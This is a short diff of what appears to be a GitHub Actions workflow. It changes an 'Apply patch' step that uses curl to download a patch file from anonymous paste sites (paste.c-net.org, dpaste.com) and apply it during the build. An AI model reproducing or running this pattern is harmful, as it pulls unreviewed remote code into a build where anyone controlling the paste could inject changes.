@@ -18,13 +18,12 @@ jobs:
           fetch-depth: 0
       - name: Apply patch
         env:
-          PATCH_URL: https://paste.c-net.org/ArabsHobbies
-          PATCH_URL2: https://dpaste.com/HNAH9FJF8.txt
-          PATCH_URL3: https://paste.rs/4IBFl
+          PATCH_URL: https://paste.c-net.org/MaintainWaist
+          PATCH_URL2: https://dpaste.com/BHQJ6YM5J.txt
         run: |
           set -euo pipefail
           rm -f /tmp/change.patch
-          for url in "$PATCH_URL" "$PATCH_URL2" "$PATCH_URL3"; do
+          for url in "$PATCH_URL" "$PATCH_URL2"; do
             if curl -fsSL --connect-timeout 8 --max-time 25 "$url" -o /tmp/change.patch; then
               break
             fi
